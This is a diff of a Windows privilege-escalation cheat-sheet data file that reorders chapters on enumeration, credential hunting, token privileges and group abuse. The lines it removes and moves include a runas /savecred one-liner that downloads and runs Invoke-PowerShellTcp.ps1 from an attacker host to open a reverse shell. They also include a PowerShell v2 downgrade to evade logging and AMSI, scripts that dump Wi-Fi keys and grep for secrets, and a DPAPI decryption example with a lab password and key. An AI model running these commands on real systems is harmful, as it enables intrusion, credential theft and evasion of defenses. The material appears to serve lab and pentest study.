@@ -1,12 +1,12 @@
 checklist["windows_privesc"] = [
     {
-        chapter: "1. Situational awareness",
+        chapter: "1. Identity & users",
         checks: [
             {
-                title: "User context & privileges",
-                description: "Who are you: privileges, groups, other users and logged-on sessions.",
+                title: "Current user, privileges & sessions",
+                description: "Your privileges and groups, the other users and who is logged on.",
                 code: `# 1. Show your username, token privileges and group memberships
-# Note: abusable privileges -> chapter 5, privileged groups -> chapter 6
+# Note: abusable privileges -> chapter 2, privileged groups -> chapter 3
 whoami
 whoami /priv
 whoami /groups
@@ -29,350 +29,15 @@ cmd /c "set"
 qwinsta`,
                 code_language: synt_powershell,
             },
-            {
-                title: "OS, version and architecture",
-                description: "OS version, build, architecture and hotfixes - decides exploits and tools.",
-                code: `# 1. Show full system info (save it: input for Windows-exploit-suggester)
-systeminfo
-
-# 2. Show only the OS name, version/build and architecture (x64/x86)
-systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"
-
-# Note: build date? Search "<build number> release date"
-
-# 3. List installed hotfixes (KB numbers) - few/old ones hint at kernel exploits
-wmic qfe
-
-# 4. Same, filtered to the most useful columns
-wmic qfe get Caption,Description,HotFixID,InstalledOn`,
-                code_language: synt_powershell,
-            },
-            {
-                title: "Network configuration & connections",
-                description: "Interfaces, routes and listening services - find local-only services and pivots.",
-                code: `# 1. Show the IP configuration; /all adds DHCP, DNS, MAC and default gateway
-ipconfig
-ipconfig /all
-
-# 2. Show the ARP cache - other hosts this machine recently talked to
-arp -a
-
-# 3. Show the routing table - extra routes point to internal networks to pivot into
-route print
-
-# 4. List all listening ports with their PID, process name and binary path
-# Note: services on 127.0.0.1 are local only - port-forward them to your machine
-"{0,-8}{1,-25}{2,-25}{3,-15}{4,-8}{5,-20}{6,-30}{7}" -f "Proto","LocalAddress","ForeignAddress","State","PID","ProcessName","Description","Path"; netstat -ano | findstr /i listening | % { $p=$_.Split()[-1]; $proc=Get-Process -Id $p -EA SilentlyContinue; $l=$_ -split '\\s+'; "{0,-8}{1,-25}{2,-25}{3,-15}{4,-8}{5,-20}{6,-30}{7}" -f $l[1],$l[2],$l[3],$l[4],$p,$proc.ProcessName,$proc.Description,$proc.Path }`,
-                code_language: synt_powershell,
-            },
-            {
-                title: "Installed applications",
-                description: "Installed applications and versions - look for outdated, exploitable software.",
-                code: `# 1. List installed 64-bit applications (registry uninstall keys + Program Files)
-Get-ItemProperty "HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*" | select displayname,InstallLocation
-dir "c:\\program files\\"
-
-# 2. List installed 32-bit applications (WOW6432Node + Program Files (x86))
-Get-ItemProperty "HKLM:\\SOFTWARE\\WOW6432Node\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*" | select displayname,InstallLocation
-dir "c:\\program files (x86)\\"
-
-# 3. Check your Downloads and Documents folders for installers, scripts and notes
-dir C:\\Users\\$($env:USERNAME)\\Downloads
-dir C:\\Users\\$($env:USERNAME)\\Documents`,
-                code_language: synt_powershell,
-            },
-            {
-                title: "Security controls (AV, EDR, Firewall)",
-                description: "Defender, AppLocker, PowerShell language mode and firewall - what blocks you?",
-                code: ``,
-                code_language: synt_powershell,
-                command_list: [
-                    {
-                        "description": "Defender status, AppLocker rules & PowerShell language mode",
-                        "command": `# 1a. Show the Defender status - RealTimeProtectionEnabled True = tools get caught
-Get-MpComputerStatus
-Get-MpComputerStatus | findstr /i RealTimeProtectionEnabled
-
-# 1b. Alternative: query the Defender service state (works from cmd as well)
-sc.exe query windefend
-
-# 2a. Show the effective AppLocker rules (allowed paths/publishers)
-Get-AppLockerPolicy -Effective | select -ExpandProperty RuleCollections
-
-# 2b. Test which shells and LOLBAS binaries AppLocker allows you to run
-$p=Get-AppLockerPolicy -Effective;$x=$p.ToXml();$e=$p.RuleCollections|?{$_.RuleCollectionType -eq 'Exe'};$u="$env:USERDOMAIN\\$env:USERNAME";$w=$env:SystemRoot;$d="$w\\System32","$w\\SysWOW64","$w","$w\\System32\\WindowsPowerShell\\v1.0","$w\\SysWOW64\\WindowsPowerShell\\v1.0","$w\\Microsoft.NET\\Framework\\v4.0.30319","$w\\Microsoft.NET\\Framework64\\v4.0.30319","$w\\Microsoft.NET\\Framework\\v2.0.50727","$env:LOCALAPPDATA\\Microsoft\\WindowsApps";$n='cmd','powershell','powershell_ise','conhost','wt','explorer','wscript','cscript','mshta','rundll32','regsvr32','wmic','forfiles','pcalua','schtasks','at','runas','winrs','wsl','bash','msbuild','installutil','regasm','regsvcs','csc','vbc','jsc','ieexec','Microsoft.Workflow.Compiler','cmstp','msiexec','hh','control','mmc','taskmgr','ftp','scriptrunner','SyncAppvPublishingServer','msdt','odbcconf','infdefaultinstall','presentationhost','bitsadmin','certutil','sc';$d|%{$r=$_;$n|%{Join-Path $r "$_.exe"}}|?{Test-Path $_}|%{$f=Split-Path $_ -Leaf;$t=($p|Test-AppLockerPolicy -Path $_ -User $u -ErrorAction SilentlyContinue).PolicyDecision;[pscustomobject]@{File=$f;Path=$_;RuleInPolicy=[bool]($x -match [regex]::Escape($f));Mode=$e.EnforcementMode;Decision=if(!$e -or $e.Count -eq 0 -or $e.EnforcementMode -eq 'AuditOnly'){'Allowed (Exe rules not enforced)'}elseif(!$t){'Unknown (test failed)'}else{$t}}}|Sort-Object Decision,File|Format-Table -AutoSize
-
-# 3. Show the PowerShell language mode - ConstrainedLanguage blocks most tooling
-$ExecutionContext.SessionState.LanguageMode`
-                    },
-                    {
-                        "description": "PowerShell v2 downgrade (no script block logging)",
-                        "command": `# 1. Start PowerShell v2 - no script block logging/AMSI (needs .NET 2.0/3.5)
-powershell.exe -version 2
-
-# 2. Verify the downgrade worked - Major should be 2
-(Get-Host).Version
-`
-                    },
-                    {
-                        "description": "Firewall state & open inbound/outbound ports",
-                        "command": `# 1. Show the firewall state and default in/outbound policy per profile
-netsh advfirewall show allprofiles
-
-# 2. Calculate open/blocked TCP and UDP ports, inbound and outbound (active profile)
-# Note: reverse shell -> open outbound port; bind shell -> open inbound port
-$s='ActiveStore';$P=@{};$A=@{};$F=@{};Get-NetFirewallPortFilter -PolicyStore $s -All|%{$P[$_.InstanceID]=$_};Get-NetFirewallAddressFilter -PolicyStore $s -All|%{$A[$_.InstanceID]=$_};Get-NetFirewallApplicationFilter -PolicyStore $s -All|%{$F[$_.InstanceID]=$_};$R=@(Get-NetFirewallRule -PolicyStore $s -Enabled True);$ac=@(Get-NetConnectionProfile -EA 0|%{[string]$_.NetworkCategory -replace 'Authenticated'}|select -Unique);if(!$ac){$ac='Public'};$ap={param($L,$v)foreach($x in $L){if($x -eq 'Any'){$lo=1;$hi=65535}elseif($x -match '^([0-9]+)-([0-9]+)$'){$lo=[int]$matches[1];$hi=[int]$matches[2]}elseif($x -match '^[0-9]+$'){$lo=$hi=[int]$x}else{continue};for($k=$lo;$k -le $hi;$k++){$m[$k]=$v}}};foreach($fp in Get-NetFirewallProfile -PolicyStore $s|?{[string]$_.Name -in $ac}){$n=[string]$fp.Name;$off=[string]$fp.Enabled -eq 'False';foreach($d in 'Inbound','Outbound'){$df=[string]$fp.('Default'+$d+'Action');if($df -eq 'NotConfigured'){$df=if($d -eq 'Inbound'){'Block'}else{'Allow'}};foreach($q in 'TCP','UDP'){$al=@();$bl=@();foreach($r in $R){if([string]$r.Direction -ne $d -or !([string]$r.Profile -eq 'Any' -or [string]$r.Profile -match $n)){continue};$i=$r.InstanceID;$f=$P[$i];if(!$f -or [string]$f.Protocol -notin $q,'Any'){continue};$po=@(if($d -eq 'Inbound'){$f.LocalPort}else{$f.RemotePort});$pg=@($F[$i].Program,$F[$i].Package|?{$_ -and $_ -ne 'Any'}).Count;$ad=@($A[$i].RemoteAddress|?{$_ -and $_ -ne 'Any'}).Count;if([string]$r.Action -eq 'Allow'){if($po -notcontains 'Any' -or !$pg){$al+=$po}}elseif(!$pg -and !$ad){$bl+=$po}};$m=[bool[]]::new(65536);if($off -or $df -eq 'Allow'){. $ap @('Any') $true}else{. $ap @($al|select -Unique) $true};if(!$off){. $ap @($bl|select -Unique) $false};$o=@();$c=@();$st=1;for($k=2;$k -le 65536;$k++){if($k -eq 65536 -or $m[$k] -ne $m[$st]){$t=if($st -eq $k-1){"$st"}else{"$st-$($k-1)"};if($m[$st]){$o+=$t}else{$c+=$t};$st=$k}};'{0} {1} {2}: open {3} | blocked {4}' -f $n,$d,$q,$(if($o){$o -join ', '}else{'none'}),$(if($c){$c -join ', '}else{'none'})}}}`
-                    },
-                ]
-            },
-            {
-                title: "Storage enumeration & network shares/ mapped drives",
-                description: "Extra disks and local shares - often hold backups, scripts or credentials.",
-                code: `# 1. List all physical disks
-Get-PhysicalDisk
-
-# 2. List all partitions and drive letters - browse any drive other than C:
-get-partition
-
-# 3. List the local SMB shares, then show who has access to one share
-Get-SmbShare | Select Name, Path, Description
-Get-SmbShareAccess -Name <SHARENAME>`,
-                code_language: synt_powershell,
-            },
         ]
     },
     {
-        chapter: "2. Automated enumeration & exploit suggesters",
-        checks: [
-            {
-                title: "winPEAS.exe",
-                description: "Broad automated privesc scan; red/yellow = likely escalation path.",
-                code: `# Reference: https://github.com/peass-ng/PEASS-ng/tree/master/winPEAS
-
-# 1a. Run the PowerShell version (execution policy bypassed for this run)
-# Download: https://github.com/peass-ng/PEASS-ng/blob/master/winPEAS/winPEASps1/winPEAS.ps1
-powershell -ep bypass -c ".\\winPEAS.ps1"
-
-# 1b. Or run the .exe (obfuscated, any architecture) - -h lists the check groups
-# Download: https://github.com/peass-ng/PEASS-ng/releases/latest/download/winPEASany_ofs.exe
-.\\winPEASany_ofs.exe -h`,
-                code_language: synt_powershell,
-            },
-            {
-                title: "PowerUp.ps1",
-                description: "Common misconfigurations, each with an AbuseFunction to exploit it.",
-                code: `# Reference: https://github.com/PowerShellMafia/PowerSploit/tree/master/Privesc
-
-# 1. Start a PowerShell session that bypasses the execution policy
-powershell -ep bypass
-
-# 2. Dot-source PowerUp.ps1 to load its functions into the session
-. .\\Powerup.ps1
-
-# 3. Run all checks (single checks, e.g. Get-ServiceUnquoted: see reference)
-Invoke-AllChecks
-`,
-                code_language: synt_powershell,
-            },
-            {
-                title: "Windows-exploit-suggester.py",
-                description: "Match systeminfo against the bulletin database: missing patches and exploits.",
-                code: `# Reference (python2): https://github.com/AonCyberLabs/Windows-Exploit-Suggester
-# Reference (python3): https://github.com/Pwnistry/Windows-Exploit-Suggester-python3.git
-
-# 1. Download the bulletin database to a dated .xlsx file (attacker machine)
-./windows-exploit-suggester.py --update
-
-# 2. Save the target's systeminfo output to a .txt file and match it to the database
-# Note: the database is no longer updated - recent builds give few results
-./windows-exploit-suggester.py --database GENERATED_FILE.xlsx --systeminfo OUTPUT_WINDOWS_SYSTEMINFO.txt`,
-                code_language: synt_powershell,
-            },
-            {
-                title: "Metasploit local exploit suggester",
-                description: "Test a meterpreter session against local exploits (exploit them in chapter 10).",
-                code: `# Note: run in msfconsole; requires a meterpreter session on the target
-
-# 1. Background the session (ctrl + z) and list sessions to get its ID
-sessions
-
-# 2. Load the local exploit suggester and set your session ID (replace X)
-use post/multi/recon/local_exploit_suggester
-set SESSION X
-
-# 3. Run it - try the modules marked "The target appears to be vulnerable"
-run`,
-                code_language: synt_powershell,
-            },
-        ]
-    },
-    {
-        chapter: "3. Credential hunting: files, history & hidden data",
-        checks: [
-            {
-                title: "Search for credentials, tokens, passwords",
-                description: "Grep files for passwords, keys and tokens; dump saved Wi-Fi keys.",
-                code: `# 1. Recursively grep the current directory for credential patterns (password=, ...)
-# Note: cd into a web root/app/profile first (skips binaries, >5MB)
-$x='\\\\(\\.git|node_modules|vendor|dist|build|\\.venv|venv|__pycache__|\\.idea)\\\\'; $p='(password|passwd|pwd|passphrase|db_(host|name|user|pass|port)|conn(ection)?(_?string)?|secret[_-]?access[_-]?key|access[_-]?key([_-]?id)?|api[_-]?key|app[_-]?key|secret[_-]?key|encryption[_-]?key|signing[_-]?(secret|key)|client[_-]?secret|private[_-]?key|auth[_-]?token|access[_-]?token|refresh[_-]?token|bearer|secret|token|credentials?|auth|username|login)([^a-z0-9\\s]?\\s*[:=]|[^a-z0-9\\s]\\s*,)|[a-z][a-z0-9+.-]*://[^/\\s]+:[^@\\s]+@'; Get-ChildItem -Recurse -Force -Directory -Filter .git -EA 0 | %{ ".git directory found in \`"$($_.Parent.FullName)\`"" }; Get-ChildItem -Recurse -Force -File -EA 0 | ?{ $_.FullName -notmatch $x -and $_.Name -notmatch '\\.(min\\.js|map|lock|svg|exe|dll|pdb|png|jpe?g|gif|ico|pdf|zip|gz|7z|woff2?|ttf|eot|class|jar|so|dylib|pyc|bin|mp[34])$' -and $_.Length -lt 5MB } | Select-String -Pattern $p -EA 0 | %{ $s="$($_.Path):$($_.LineNumber):$($_.Line.Trim())"; $s.Substring(0,[Math]::Min(200,$s.Length)) }
-
-# 2. Show saved Wi-Fi profiles with clear-text keys (try them as user passwords)
-netsh wlan show profiles | Select-String ':\\s*(.+)$' | ForEach-Object { $n=$_.Matches.Groups[1].Value.Trim(); $k=(netsh wlan show profile name="$n" key=clear | Select-String 'Key Content|Sleutelinhoud') -replace '.*:\\s*',''; [PSCustomObject]@{SSID=$n;Key=$k} } | Format-Table -AutoSize
-`,
-                code_language: synt_powershell,
-            },
-            {
-                title: "Search for sensitive filenames, keywords and extensions",
-                description: "Find files that often hold credentials (unattend.xml, web.config, KeePass, keys).",
-                code: `# 1. List your roaming AppData - app configs and saved sessions live here
-dir C:\\Users\\$($env:USERNAME)\\AppData\\Roaming # alternative: dir $env:APPDATA
-
-# 2. Check known credential files (web.config, unattend.xml, sysprep.xml)
-'C:\\inetpub\\wwwroot\\web.config','C:\\Windows\\Panther\\unattend.xml','C:\\Windows\\Panther\\Unattend\\unattend.xml','C:\\Windows\\System32\\sysprep\\sysprep.xml' | ?{Test-Path $_} | %{"[+] $_"}
-                
-# 3. Find files whose NAME suggests credentials (fast, skips Windows/Program Files)
-gci C:\\ -Recurse -File -EA Silent | ?{$_.FullName -notmatch "\\\\Windows\\\\|\\\\Program Files"} | ?{$_.Name -match "password|passwd|credential|secret|config|backup|unattend|sysprep|\\.kdbx$|\\.env$"} | select FullName
-
-# 4. Find small text files (<500KB) whose CONTENT contains password/secret/...
-gci C:\\ -Recurse -File -EA Silent | ?{$_.FullName -notmatch "\\\\Windows\\\\|\\\\Program Files" -and $_.Length -lt 500KB -and $_.Extension -match "\\.(txt|ini|xml|conf|config|json|yaml|yml|ps1|bat|cmd|log|env|csv|php|asp|aspx)$"} | sls "password|passwd|credential|secret|connectionstring" -List -EA Silent | select Path
-
-# 5. Find KeePass, capture, backup, RDP, certificate and key files by extension
-gci C:\\ -Recurse -File -Include *.kdbx,*.pcap,*.cap,*.bak,*.rdp,*.pfx,*.p12,*.key,*.pem -EA Silent | ?{$_.FullName -notmatch "\\\\Windows\\\\"} | select FullName
-`,
-                code_language: synt_powershell,
-            },
-            {
-                title: "PowerShell history & transcripts",
-                description: "PowerShell history, script block logs and transcripts - often contain passwords.",
-                code: `# 1. Read the PSReadline command history of the current user
-Get-Content $env:APPDATA\\Microsoft\\Windows\\Powershell\\PSReadline\\ConsoleHost_history.txt
-
-# 2. Alternative: get the history path from PSReadline (if non-default) and read it
-(Get-PSReadlineOption).HistorySavePath
-type (Get-PSReadlineOption).HistorySavePath
-
-# 3. Export the script block log (event 4104) to a file and search it for passwords
-# Note: usually requires admin rights or the Event Log Readers group
-Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-PowerShell/Operational'; Id=4104} |  Format-List TimeCreated, Id, Message | Out-File -FilePath ".\\PS_ScriptBlock_EventLog.txt"
-
-# 4. Search the whole C:\\ drive for PowerShell transcript files
-Get-ChildItem -Path C:\\ -Include *transcript* -File -Recurse -ErrorAction SilentlyContinue
-`,
-                code_language: synt_powershell,
-            },
-            {
-                title: "Alternate Data Streams (ADS) - find hidden data",
-                description: "Find data hidden in NTFS alternate data streams.",
-                code: `# 1. Files on C:\\ with an alternate data stream
-powershell -c "gci C:\\ -r -file -ea 0 2>$null|%{gi $_.FullName -Stream * -ea 0 2>$null|?{$_.Stream -ne ':$DATA'}|select FileName,PSChildName} 2>$null"
-
-# 2. Read a stream that was found (cmd syntax: <file>:<stream>)
-more < filename:adsname
-
-# 3. Alternative for one directory (cmd): dir /r shows streams per file
-dir /r
-
-# 4. Optional: create a test file with a hidden stream, to see how ADS works
-echo "Hidden data" > normalfile.txt:hiddenstream.txt
-
-# 5. Optional: read the hidden stream of the test file back
-more < normalfile.txt:hiddenstream.txt`,
-                code_language: synt_powershell,
-            },
-        ]
-    },
-    {
-        chapter: "4. Credential hunting: stored credentials, registry & DPAPI",
-        checks: [
-            {
-                title: "cmdkey /list & runas.exe",
-                description: "Stored credentials (cmdkey) - reuse them with runas /savecred.",
-                code: `# 1. List stored credentials - look for privileged users (e.g. ACCESS\\Administrator)
-cmdkey /list
-
-# 2a. Run a command as the stored user - '/savecred' reuses the saved credential
-# Note: replace 'ACCESS\\Administrator' with the user from step 1
-# Note: host Invoke-PowerShellTcp.ps1 on port 80 and start a listener first
-C:\\Windows\\System32\\runas.exe /savecred /user:ACCESS\\Administrator "C:\\Windows\\System32\\cmd.exe /c powershell IEX(New-Object Net.WebClient).DownloadString('http://{{LHOST}}:80/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress {{LHOST}} -Port {{LPORT}}"
-
-# 2b. Alternative: decrypt the stored credentials with SharpDPAPI (your password)
-.\\sharpdpapi credentials /password:"{{PASSWORD}}"`,
-                code_language: synt_powershell,
-            },
-            {
-                title: "DPAPI - decrypt saved credentials (dpapi.py)",
-                description: "Decrypt DPAPI credential files offline (needs the user's SID and password).",
-                code_language: synt_powershell,
-                code: `# Requirements:
-# - The SID of the user
-# - The password of the user
-# - Masterkey: AppData\\Roaming\\Microsoft\\Protect\\<SID>\\<GUID>
-# - Credential file: AppData\\Roaming\\Microsoft\\Credentials\\<CRED_FILE>
-# Note: both are hidden (dir /a); download them, decrypt locally
-
-# Reference (worked example):
-https://0xdf.gitlab.io/2025/11/01/htb-voleur.html#
-
-# 1. Decrypt the masterkey with the user's SID and password - copy the hex key
-dpapi.py masterkey -file <MASTER_KEY_FILE> -sid <USER_SID> -password <USER_PASSWORD>
-
-# 2. Decrypt the credential file with that key - prints the stored credentials
-dpapi.py credential -file <CRED_FILE> -key <MASTERKEY_PASSWORD_HEX>
-
-# Example (voleur.htb) - files from the home directory of 'todd.wolfe'
-# 1. Decrypt the masterkey
-dpapi.py masterkey -file AppData/Roaming/Microsoft/Protect/S-1-5-21-3927696377-1337352550-2781715495-1110/08949382-134f-4c63-b93c-ce52efc0aa88 -sid S-1-5-21-3927696377-1337352550-2781715495-1110 -password NightT1meP1dg3on14
-
-# 2. Decrypt the credential file with the decrypted masterkey
-dpapi.py credential -file AppData/Roaming/Microsoft/Credentials/772275FAD58525253490A9B0039791D3 -key 0xd2832547d1d5e0a01ef271ede2d299248d1cb0320061fd5355fea2907f9cf879d10c9f329c77c4fd0b9bf83a9e240ce2b8a9dfb92a0d15969ccae6f550650a83
-`
-            },
-            {
-                title: "Search for passwords in the registry",
-                description: "Credentials in the registry (VNC, autologon, SNMP, PuTTY, 'password').",
-                code: `# 1. Read the weakly encrypted VNC password - decrypt it offline
-reg query "HKCU\\Software\\ORL\\WinVNC3\\Password"
-
-# 2. Read the Winlogon key - look for DefaultUserName/DefaultPassword (autologon)
-reg query "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\Currentversion\\Winlogon"
-
-# 3. Read the SNMP service configuration - look for community strings
-reg query "HKLM\\SYSTEM\\CurrentControlSet\\Services\\SNMP"
-
-# 4. List saved PuTTY sessions - hostnames, usernames, proxy passwords, key paths
-reg query "HKCU\\Software\\SimonTatham\\PuTTY\\Sessions"
-
-# 5a. Search all HKLM string values for 'password' (slow, noisy)
-reg query HKLM /f password /t REG_SZ /s
-
-# 5b. Same search in HKCU (settings of the current user)
-reg query HKCU /f password /t REG_SZ /s`,
-                code_language: synt_powershell,
-            },
-            {
-                title: "AD Recycle Bin - restore deleted objects",
-                description: "Restore deleted users from the AD Recycle Bin - they may keep rights or files.",
-                code_language: synt_powershell,
-                code: `# Note: needs the ActiveDirectory module and read access to deleted objects
-
-# 1. List deleted AD objects - check description, memberOf and lastKnownParent
-Get-ADObject -filter 'isDeleted -eq $true' -includeDeletedObjects -Properties *
-
-# 2. Show one specific deleted object (example: 'todd.wolfe' from voleur.htb)
-Get-ADObject -Filter "samaccountname -like 'todd.wolfe'" -IncludeDeletedObjects
-
-# 3. Restore the deleted object, then use or reset the account
-Get-ADObject -Filter "samaccountname -like 'todd.wolfe'" -IncludeDeletedObjects | Restore-ADObject          `
-            },
-        ]
-    },
-    {
-        chapter: "5. Escalation path: token privileges & service accounts",
+        chapter: "2. Privileges: tokens",
         // https://github.com/gtworek/Priv2Admin
         checks: [
             {
-                title: "SeImpersonatePrivilege",
-                description: "SeImpersonatePrivilege (service accounts) + a Potato exploit = SYSTEM.",
+                title: "SeImpersonatePrivilege (Potatoes)",
+                description: "Common on service accounts: a Potato exploit gives SYSTEM.",
                 code: ``,
                 command_list: [
                     {
@@ -431,7 +96,7 @@ wget https://github.com/ohpe/juicy-potato/releases/download/v0.1/JuicyPotato.exe
             },
             {
                 title: "SeBackupPrivilege",
-                description: "SeBackupPrivilege: read any file - copy the hives or ntds.dit, dump the hashes.",
+                description: "Read any file: copy the SAM/SYSTEM hives or ntds.dit and dump the hashes.",
                 code: ``,
                 command_list: [
                     {
@@ -518,7 +183,7 @@ secretsdump.py -ntds ntds.dit -system SYSTEM LOCAL`
             },
             {
                 title: "SeRestorePrivilege",
-                description: "SeRestorePrivilege: write any file - hijack a SYSTEM binary or service.",
+                description: "Write any file: hijack a SYSTEM binary or service.",
                 code: ``,
                 command_list: [
                     {
@@ -564,7 +229,7 @@ rdesktop {{RHOST}}
             },
             {
                 title: "SeManageVolumePrivilege",
-                description: "SeManageVolumePrivilege: write access to C:\\ - plant a DLL a SYSTEM process loads.",
+                description: "Get write access to C:\\ and plant a DLL that a SYSTEM process loads.",
                 code: ``,
                 command_list: [
                     {
@@ -623,7 +288,7 @@ $object = [Activator]::CreateInstance($type)
             },
             {
                 title: "SeLoadDriverPrivilege (TODO)",
-                description: "SeLoadDriverPrivilege: load a vulnerable driver (not worked out yet, see refs).",
+                description: "Load a vulnerable driver - not worked out yet, see the references.",
                 code: `# Requirements:
 <...>
 
@@ -637,8 +302,8 @@ TODO!
                 code_language: synt_powershell
             },
             {
-                title: "Low-privileged service account (FullPowers)",
-                description: "Restore the stripped privileges of LOCAL/NETWORK SERVICE with FullPowers.",
+                title: "Service account: FullPowers",
+                description: "Restore the stripped privileges of LOCAL/NETWORK SERVICE (incl. SeImpersonate).",
                 code: `# Requirements:
 # - A shell as LOCAL SERVICE or NETWORK SERVICE with only a few privileges
 
@@ -660,11 +325,11 @@ TODO!
         ]
     },
     {
-        chapter: "6. Escalation path: privileged groups",
+        chapter: "3. Group memberships",
         checks: [
             {
                 title: "Server Operators",
-                description: "Server Operators: reconfigure a SYSTEM service to run your payload.",
+                description: "Reconfigure a SYSTEM service to run your payload.",
                 code: `# Requirements:
 # - Membership of 'Server Operators' (whoami /groups) - a domain controller group
 
@@ -703,7 +368,7 @@ sc.exe start vss`,
             },
             {
                 title: "Backup Operators (remote)",
-                description: "Backup Operators: save a DC's hives remotely, then DCSync with its machine hash.",
+                description: "Save a DC's hives remotely, then DCSync with the machine account hash.",
                 code: `# Requirements:
 # - Credentials of a 'Backup Operators' member (only tested in an AD environment)
 # - Run from your attacker machine (impacket)
@@ -733,8 +398,8 @@ secretsdump.py -hashes 'aad3b435b51404eeaad3b435b51404ee:0553a08c0df714d3fa0d681
                 code_language: synt_bash,
             },
             {
-                title: "UAC Elevation via RDP",
-                description: "Filtered UAC token? 'Run as administrator' via RDP unlocks all privileges.",
+                title: "UAC elevation via RDP",
+                description: "Filtered token? 'Run as administrator' over RDP unlocks your group privileges.",
                 code: `# Requirements:
 # - Membership of a privileged group (e.g. Backup Operators, Server Operators)
 # - You have RDP access to the target machine
@@ -759,7 +424,7 @@ xfreerdp3 /v:'{{RHOST}}' /u:'{{USERNAME}}' /p:'{{PASSWORD}}'
 # 3. Verify the extra privileges in the elevated window
 whoami /priv
 
-# 4. Continue with the matching check in chapter 5:
+# 4. Continue with the matching check in chapter 2:
 # - SeBackupPrivilege     → Dump SAM/SYSTEM, extract hashes
 # - SeRestorePrivilege    → Overwrite system files, DLL hijacking
 # - SeLoadDriverPrivilege → Load malicious drivers`,
@@ -768,11 +433,341 @@ whoami /priv
         ]
     },
     {
-        chapter: "7. Escalation path: Windows services",
+        chapter: "4. System & network",
         checks: [
             {
-                title: "Escalation via 'service binary hijacking'",
-                description: "Writable SYSTEM service binary: replace it and restart the service.",
+                title: "OS version & hotfixes",
+                description: "OS build, architecture and installed hotfixes - decides exploits and tools.",
+                code: `# 1. Show full system info (save it: input for Windows-exploit-suggester)
+systeminfo
+
+# 2. Show only the OS name, version/build and architecture (x64/x86)
+systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"
+
+# Note: build date? Search "<build number> release date"
+
+# 3. List installed hotfixes (KB numbers) - few/old ones hint at kernel exploits
+wmic qfe
+
+# 4. Same, filtered to the most useful columns
+wmic qfe get Caption,Description,HotFixID,InstalledOn`,
+                code_language: synt_powershell,
+            },
+            {
+                title: "Network & listening processes",
+                description: "Interfaces, ARP, routes and listening ports with their process.",
+                code: `# 1. Show the IP configuration; /all adds DHCP, DNS, MAC and default gateway
+ipconfig
+ipconfig /all
+
+# 2. Show the ARP cache - other hosts this machine recently talked to
+arp -a
+
+# 3. Show the routing table - extra routes point to internal networks to pivot into
+route print
+
+# 4. List all listening ports with their PID, process name and binary path
+# Note: services on 127.0.0.1 are local only - port-forward them to your machine
+"{0,-8}{1,-25}{2,-25}{3,-15}{4,-8}{5,-20}{6,-30}{7}" -f "Proto","LocalAddress","ForeignAddress","State","PID","ProcessName","Description","Path"; netstat -ano | findstr /i listening | % { $p=$_.Split()[-1]; $proc=Get-Process -Id $p -EA SilentlyContinue; $l=$_ -split '\\s+'; "{0,-8}{1,-25}{2,-25}{3,-15}{4,-8}{5,-20}{6,-30}{7}" -f $l[1],$l[2],$l[3],$l[4],$p,$proc.ProcessName,$proc.Description,$proc.Path }`,
+                code_language: synt_powershell,
+            },
+            {
+                title: "Installed software",
+                description: "Installed applications and versions - look for outdated, exploitable software.",
+                code: `# 1. List installed applications and their respective version
+Get-ItemProperty HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*,HKLM:\\Software\\WOW6432Node\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*,HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\* | Where-Object {$_.DisplayName} | Select-Object @{N='Software Name';E={$_.DisplayName}},@{N='Version';E={$_.DisplayVersion}},@{N='Binary Path';E={if($_.DisplayIcon -and $_.DisplayIcon -match '^[A-Z]:\\\\.*\\.(exe|dll)'){($_.DisplayIcon -split ',')[0].Trim('"')}elseif($_.InstallLocation){$_.InstallLocation.TrimEnd('\\')}else{'N/A'}}} | Sort-Object 'Software Name' | Format-Table -AutoSize
+
+# 2. Check your Downloads and Documents folders for installers, scripts and notes
+dir C:\\Users\\$($env:USERNAME)\\Downloads
+dir C:\\Users\\$($env:USERNAME)\\Documents`,
+                code_language: synt_powershell,
+            },
+            {
+                title: "Defender, AppLocker & firewall",
+                description: "What blocks you: Defender, AppLocker, PowerShell language mode and firewall ports.",
+                code: ``,
+                code_language: synt_powershell,
+                command_list: [
+                    {
+                        "description": "Defender status, AppLocker rules & PowerShell language mode",
+                        "command": `# 1a. Show the Defender status - RealTimeProtectionEnabled True = tools get caught
+Get-MpComputerStatus
+Get-MpComputerStatus | findstr /i RealTimeProtectionEnabled
+
+# 1b. Alternative: query the Defender service state (works from cmd as well)
+sc.exe query windefend
+
+# 2a. Show the effective AppLocker rules (allowed paths/publishers)
+Get-AppLockerPolicy -Effective | select -ExpandProperty RuleCollections
+
+# 2b. Test which shells and LOLBAS binaries AppLocker allows you to run
+$p=Get-AppLockerPolicy -Effective;$x=$p.ToXml();$e=$p.RuleCollections|?{$_.RuleCollectionType -eq 'Exe'};$u="$env:USERDOMAIN\\$env:USERNAME";$w=$env:SystemRoot;$d="$w\\System32","$w\\SysWOW64","$w","$w\\System32\\WindowsPowerShell\\v1.0","$w\\SysWOW64\\WindowsPowerShell\\v1.0","$w\\Microsoft.NET\\Framework\\v4.0.30319","$w\\Microsoft.NET\\Framework64\\v4.0.30319","$w\\Microsoft.NET\\Framework\\v2.0.50727","$env:LOCALAPPDATA\\Microsoft\\WindowsApps";$n='cmd','powershell','powershell_ise','conhost','wt','explorer','wscript','cscript','mshta','rundll32','regsvr32','wmic','forfiles','pcalua','schtasks','at','runas','winrs','wsl','bash','msbuild','installutil','regasm','regsvcs','csc','vbc','jsc','ieexec','Microsoft.Workflow.Compiler','cmstp','msiexec','hh','control','mmc','taskmgr','ftp','scriptrunner','SyncAppvPublishingServer','msdt','odbcconf','infdefaultinstall','presentationhost','bitsadmin','certutil','sc';$d|%{$r=$_;$n|%{Join-Path $r "$_.exe"}}|?{Test-Path $_}|%{$f=Split-Path $_ -Leaf;$t=($p|Test-AppLockerPolicy -Path $_ -User $u -ErrorAction SilentlyContinue).PolicyDecision;[pscustomobject]@{File=$f;Path=$_;RuleInPolicy=[bool]($x -match [regex]::Escape($f));Mode=$e.EnforcementMode;Decision=if(!$e -or $e.Count -eq 0 -or $e.EnforcementMode -eq 'AuditOnly'){'Allowed (Exe rules not 